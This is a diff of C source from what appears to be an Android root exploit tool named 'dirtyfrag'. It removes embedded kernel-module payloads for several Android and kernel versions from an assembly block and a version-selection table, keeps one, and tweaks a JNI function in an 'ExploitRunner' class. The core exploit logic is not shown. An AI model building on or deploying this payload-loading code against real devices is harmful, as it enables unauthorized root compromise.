@@ -314,22 +314,6 @@ int find_hook_target(const char *lib, const char *sym,
 
 asm(
     ".section .rodata\n"
-    ".global dirtyfrag_ko_12_5_10_start\n.global dirtyfrag_ko_12_5_10_end\n"
-    "dirtyfrag_ko_12_5_10_start:\n.incbin \"ko/dirtyfrag-android12-5.10.ko\"\ndirtyfrag_ko_12_5_10_end:\n"
-    ".global dirtyfrag_ko_13_5_10_start\n.global dirtyfrag_ko_13_5_10_end\n"
-    "dirtyfrag_ko_13_5_10_start:\n.incbin \"ko/dirtyfrag-android13-5.10.ko\"\ndirtyfrag_ko_13_5_10_end:\n"
-    ".global dirtyfrag_ko_13_5_15_start\n.global dirtyfrag_ko_13_5_15_end\n"
-    "dirtyfrag_ko_13_5_15_start:\n.incbin \"ko/dirtyfrag-android13-5.15.ko\"\ndirtyfrag_ko_13_5_15_end:\n"
-    ".global dirtyfrag_ko_14_5_15_start\n.global dirtyfrag_ko_14_5_15_end\n"
-    "dirtyfrag_ko_14_5_15_start:\n.incbin \"ko/dirtyfrag-android14-5.15.ko\"\ndirtyfrag_ko_14_5_15_end:\n"
-    ".global dirtyfrag_ko_14_6_1_start\n.global dirtyfrag_ko_14_6_1_end\n"
-    "dirtyfrag_ko_14_6_1_start:\n.incbin \"ko/dirtyfrag-android14-6.1.ko\"\ndirtyfrag_ko_14_6_1_end:\n"
-    ".global dirtyfrag_ko_15_6_6_start\n.global dirtyfrag_ko_15_6_6_end\n"
-    "dirtyfrag_ko_15_6_6_start:\n.incbin \"ko/dirtyfrag-android15-6.6.ko\"\ndirtyfrag_ko_15_6_6_end:\n"
-    ".global dirtyfrag_ko_16_6_12_start\n.global dirtyfrag_ko_16_6_12_end\n"
-    "dirtyfrag_ko_16_6_12_start:\n.incbin \"ko/dirtyfrag-android16-6.12.ko\"\ndirtyfrag_ko_16_6_12_end:\n"
-    ".global dirtyfrag_ko_17_6_18_start\n.global dirtyfrag_ko_17_6_18_end\n"
-    "dirtyfrag_ko_17_6_18_start:\n.incbin \"ko/dirtyfrag-android17-6.18.ko\"\ndirtyfrag_ko_17_6_18_end:\n"
     ".global dirtyfrag_ko_16_5_4_start\n.global dirtyfrag_ko_16_5_4_end\n"
     "dirtyfrag_ko_16_5_4_start:\n.incbin \"ko/dirtyfrag-android16-5.4.ko\"\ndirtyfrag_ko_16_5_4_end:\n"
 );
@@ -340,14 +324,6 @@ asm(
     "splice_helper_start:\n.incbin \"splicehelper\"\nsplice_helper_end:\n"
 );
 
-extern char dirtyfrag_ko_12_5_10_start[], dirtyfrag_ko_12_5_10_end[];
-extern char dirtyfrag_ko_13_5_10_start[], dirtyfrag_ko_13_5_10_end[];
-extern char dirtyfrag_ko_13_5_15_start[], dirtyfrag_ko_13_5_15_end[];
-extern char dirtyfrag_ko_14_5_15_start[], dirtyfrag_ko_14_5_15_end[];
-extern char dirtyfrag_ko_14_6_1_start[],  dirtyfrag_ko_14_6_1_end[];
-extern char dirtyfrag_ko_15_6_6_start[],  dirtyfrag_ko_15_6_6_end[];
-extern char dirtyfrag_ko_16_6_12_start[], dirtyfrag_ko_16_6_12_end[];
-extern char dirtyfrag_ko_17_6_18_start[], dirtyfrag_ko_17_6_18_end[];
 extern char dirtyfrag_ko_16_5_4_start[], dirtyfrag_ko_16_5_4_end[];
 extern char splice_helper_start[], splice_helper_end[];
 
@@ -355,14 +331,6 @@ struct KoImage { int android_release, kver_major, kver_minor; const char *start,
 
 static const struct KoImage *select_ko_image(int andr, int major, int minor) {
     static const struct KoImage imgs[] = {
-        {12, 5, 10, dirtyfrag_ko_12_5_10_start, dirtyfrag_ko_12_5_10_end},
-        {13, 5, 10, dirtyfrag_ko_13_5_10_start, dirtyfrag_ko_13_5_10_end},
-        {13, 5, 15, dirtyfrag_ko_13_5_15_start, dirtyfrag_ko_13_5_15_end},
-        {14, 5, 15, dirtyfrag_ko_14_5_15_start, dirtyfrag_ko_14_5_15_end},
-        {14, 6,  1, dirtyfrag_ko_14_6_1_start,  dirtyfrag_ko_14_6_1_end},
-        {15, 6,  6, dirtyfrag_ko_15_6_6_start,  dirtyfrag_ko_15_6_6_end},
-        {16, 6, 12, dirtyfrag_ko_16_6_12_start, dirtyfrag_ko_16_6_12_end},
-        {17, 6, 18, dirtyfrag_ko_17_6_18_start, dirtyfrag_ko_17_6_18_end},
         {16, 5, 4, dirtyfrag_ko_16_5_4_start, dirtyfrag_ko_16_5_4_end},
     };
     for (size_t i = 0; i < sizeof(imgs)/sizeof(imgs[0]); i++) {
@@ -779,7 +747,7 @@ static int window_abort_requested(struct Reporter *reporter) {
 
 /* Java closes the 300-second native window after the real uid=0 check. */
 JNIEXPORT void JNICALL
-Java_df_root_ExploitRunner_nativeCloseWindow(JNIEnv *env, jclass clz __attribute__((unused))) {
+Java_df_root_ExploitRunner_nativeCloseWindow(JNIEnv *env __attribute__((unused)), jclass clz __attribute__((unused))) {
     g_window_close = 1;
     __sync_synchronize();
 }
